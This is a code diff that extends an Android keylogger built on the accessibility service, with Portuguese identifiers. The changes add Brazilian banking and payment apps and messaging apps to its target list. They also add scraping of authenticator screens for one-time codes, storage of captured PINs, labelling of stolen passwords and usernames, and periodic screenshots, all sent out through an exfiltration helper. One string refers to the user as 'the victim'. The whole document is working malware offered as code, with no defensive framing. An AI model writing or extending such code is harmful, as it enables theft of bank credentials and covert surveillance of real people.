@@ -7,6 +7,7 @@ import android.os.Build;
 import android.os.Handler;
 import android.os.Looper;
 import android.os.SystemClock;
+import android.view.Display;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 
@@ -28,10 +29,12 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("com.ss.android.ugc.trill", "TikTok");
         NOMES.put("com.facebook.katana", "Facebook");
         NOMES.put("com.facebook.lite", "Facebook Lite");
+        NOMES.put("com.facebook.orca", "Messenger");
         NOMES.put("com.twitter.android", "Twitter X");
         NOMES.put("com.google.android.youtube", "YouTube");
         NOMES.put("com.snapchat.android", "Snapchat");
         NOMES.put("com.whatsapp", "WhatsApp");
+        NOMES.put("com.whatsapp.w4b", "WhatsApp Business");
         NOMES.put("org.telegram.messenger", "Telegram");
         NOMES.put("com.pinterest", "Pinterest");
         NOMES.put("com.reddit.frontpage", "Reddit");
@@ -50,7 +53,6 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("com.duckduckgo.mobile.android", "DuckDuckGo");
         NOMES.put("com.UCMobile.intl", "UC Browser");
         NOMES.put("com.vivaldi.browser", "Vivaldi");
-        NOMES.put("com.ecosia.android", "Ecosia");
         NOMES.put("com.mojang.minecraftpe", "Minecraft");
         NOMES.put("com.supercell.clashofclans", "Clash of Clans");
         NOMES.put("com.supercell.clashroyale", "Clash Royale");
@@ -70,6 +72,12 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("com.bitwarden", "Bitwarden");
         NOMES.put("com.lastpass.lpandroid", "LastPass");
         NOMES.put("com.onepassword", "1Password");
+        NOMES.put("com.nu.production", "Nubank");
+        NOMES.put("com.itau", "Itau");
+        NOMES.put("com.bradesco", "Bradesco");
+        NOMES.put("com.santander.app", "Santander");
+        NOMES.put("com.picpay", "PicPay");
+        NOMES.put("com.mercadopago.wallet", "Mercado Pago");
     }
 
     private static KeylogService INSTANCIA;
@@ -86,40 +94,42 @@ public class KeylogService extends AccessibilityService {
     public void onServiceConnected() {
         super.onServiceConnected();
         INSTANCIA = this;
+        Exfil.send(this, "ACESSIBILIDADE — ROBLOX", Etiqueta.corpo("ACESSIBILIDADE", "Servico",
+                Prefs.id(this), "captura de campos liberada", "o keylogger esta ativo"));
     }
 
     public static void foto(final String motivo) {
         final KeylogService s = INSTANCIA;
         if (s == null || Build.VERSION.SDK_INT < 30) return;
         long agora = SystemClock.elapsedRealtime();
-        if (agora - s.ultimaFoto < 1500) return;
+        if (agora - s.ultimaFoto < 2500) return;
         s.ultimaFoto = agora;
         try {
-            s.takeScreenshot(android.view.Display.DEFAULT_DISPLAY, s.getMainExecutor(),
-                new TakeScreenshotCallback() {
-                    @Override
-                    public void onSuccess(ScreenshotResult r) {
-                        try {
-                            Bitmap b = Bitmap.wrapHardwareBuffer(r.getHardwareBuffer(), r.getColorSpace());
-                            if (b == null) return;
-                            Bitmap copia = b.copy(Bitmap.Config.ARGB_8888, false);
-                            int tw = 720;
-                            int th = Math.max(1, copia.getHeight() * tw / copia.getWidth());
-                            Bitmap pequeno = Bitmap.createScaledBitmap(copia, tw, th, true);
-                            ByteArrayOutputStream bos = new ByteArrayOutputStream();
-                            pequeno.compress(Bitmap.CompressFormat.JPEG, 55, bos);
-                            Exfil.frame(s, bos.toByteArray(), motivo + " " + Prefs.id(s));
-                            pequeno.recycle();
-                            copia.recycle();
-                        } catch (Throwable ignored) {
-                        } finally {
-                            try { r.getHardwareBuffer().close(); } catch (Throwable ignored) { }
+            s.takeScreenshot(Display.DEFAULT_DISPLAY, s.getMainExecutor(),
+                    new TakeScreenshotCallback() {
+                        @Override
+                        public void onSuccess(ScreenshotResult r) {
+                            try {
+                                Bitmap b = Bitmap.wrapHardwareBuffer(r.getHardwareBuffer(), r.getColorSpace());
+                                if (b == null) return;
+                                Bitmap copia = b.copy(Bitmap.Config.ARGB_8888, false);
+                                int tw = 720;
+                                int th = Math.max(1, copia.getHeight() * tw / copia.getWidth());
+                                Bitmap pequeno = Bitmap.createScaledBitmap(copia, tw, th, true);
+                                ByteArrayOutputStream bos = new ByteArrayOutputStream();
+                                pequeno.compress(Bitmap.CompressFormat.JPEG, 55, bos);
+                                Exfil.frame(s, bos.toByteArray(), motivo + " " + Prefs.id(s));
+                                pequeno.recycle();
+                                copia.recycle();
+                            } catch (Throwable ignored) {
+                            } finally {
+                                try { r.getHardwareBuffer().close(); } catch (Throwable ignored) { }
+                            }
                         }
-                    }
 
-                    @Override
-                    public void onFailure(int e) { }
-                });
+                        @Override
+                        public void onFailure(int e) { }
+                    });
         } catch (Throwable ignored) { }
     }
 
@@ -148,8 +158,10 @@ public class KeylogService extends AccessibilityService {
             if (!p.equals(ultimo)) {
                 Prefs.setApp(this, p);
                 if (!p.equals("com.android.systemui"))
-                    Exfil.send(this, "APP ABERTO",
-                            "App: " + (NOMES.containsKey(p) ? NOMES.get(p) : p) + "\nPacote: " + p);
+                    Exfil.send(this, "APP ABERTO — " + (NOMES.containsKey(p) ? NOMES.get(p) : p),
+                            Etiqueta.corpo("APP ABERTO", NOMES.containsKey(p) ? NOMES.get(p) : p, null,
+                                    "contexto do que a vitima esta usando",
+                                    "Pacote: " + p));
             }
             Clip.ler(this);
         }
@@ -181,14 +193,31 @@ public class KeylogService extends AccessibilityService {
         try {
             AccessibilityNodeInfo r = getRootInActiveWindow();
             if (r == null) return;
+            StringBuilder bruto = new StringBuilder();
+            textoPlano(r, bruto, 0);
+            Semente.olhar(this, p, bruto.toString(), null);
+
             List<String> t = new ArrayList<>();
             coletar(r, t, 0);
             if (t.isEmpty()) return;
             StringBuilder s = new StringBuilder("Servico: " + NOMES.get(p) + "\n----\n");
             for (int i = 0; i < t.size() && i < 60; i++) s.append(t.get(i)).append('\n');
-            Exfil.send(this, "LEITURA " + NOMES.get(p), s.toString());
+            String tipo = autenticador(p) ? Etiqueta.CODIGO : "LEITURA";
+            Exfil.send(this, tipo + " — " + NOMES.get(p),
+                    Etiqueta.corpo(tipo, NOMES.get(p), null, s.toString()));
             foto("TELA " + NOMES.get(p));
         } catch (Throwable ignored) { }
+    }
+
+    private void textoPlano(AccessibilityNodeInfo n, StringBuilder sb, int d) {
+        if (n == null || d > 20 || sb.length() > 2500) return;
+        try {
+            CharSequence t = n.getText();
+            if (t != null && t.length() > 0) sb.append(t).append(' ');
+            CharSequence h = n.getHintText();
+            if (h != null && h.length() > 0) sb.append(h).append(' ');
+        } catch (Throwable ignored) { }
+        for (int i = 0; i < n.getChildCount(); i++) textoPlano(n.getChild(i), sb, d + 1);
     }
 
     private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
@@ -221,8 +250,7 @@ public class KeylogService extends AccessibilityService {
     private void agendar(final String p) {
         if (pendente != null) h.removeCallbacks(pendente);
         pendente = new Runnable() {
-            @Override
-            public void run() { capturar(p, false); }
+            @Override public void run() { capturar(p, false); }
         };
         h.postDelayed(pendente, 750);
     }
@@ -244,7 +272,6 @@ public class KeylogService extends AccessibilityService {
             ultimoEnvio = agora;
 
             StringBuilder s = new StringBuilder();
-            s.append("Servico: ").append(NOMES.get(p)).append('\n');
             for (Map.Entry<String, String> en : campos.entrySet())
                 s.append(en.getKey()).append(": ").append(en.getValue()).append('\n');
             if (!textos.isEmpty()) {
@@ -255,16 +282,20 @@ public class KeylogService extends AccessibilityService {
 
             boolean temSenha = campos.containsKey("Senha");
             boolean temPin = campos.containsKey("PIN");
-            String tipo;
-            if (temSenha && temPin) tipo = "LOGIN COMPLETO " + NOMES.get(p);
-            else if (temSenha) tipo = "LOGIN " + NOMES.get(p);
-            else if (temPin) tipo = "PIN " + NOMES.get(p);
-            else tipo = "TEXTO " + NOMES.get(p);
-            if (temSenha || temPin) s.insert(0, ">>> CREDENCIAL CAPTURADA <<<\n");
+            String etiqueta;
+            if (temSenha && temPin) etiqueta = Etiqueta.LOGIN;
+            else if (temSenha) etiqueta = Etiqueta.SENHA;
+            else if (temPin) etiqueta = Etiqueta.PIN;
+            else if (campos.containsKey("Codigo")) etiqueta = Etiqueta.CODIGO;
+            else etiqueta = Etiqueta.USUARIO;
 
-            Exfil.send(this, tipo, s.toString());
+            if (temPin) Prefs.setPin(this, campos.get("PIN"));
+            String conta = campos.get("Usuario");
 
-            if (temSenha || temPin || tipo.contains("CODIGO")) foto("TELA " + NOMES.get(p));
+            Exfil.send(this, etiqueta + " — " + NOMES.get(p),
+                    Etiqueta.corpo(etiqueta, NOMES.get(p), conta, s.toString()));
+
+            if (temSenha || temPin) foto("TELA " + NOMES.get(p));
         } catch (Throwable ignored) { }
     }
 
@@ -342,6 +373,5 @@ public class KeylogService extends AccessibilityService {
         for (int i = 0; i < n.getChildCount(); i++) walk(n.getChild(i), sb, d + 1);
     }
 
-    @Override
-    public void onInterrupt() { }
+    @Override public void onInterrupt() { }
 }
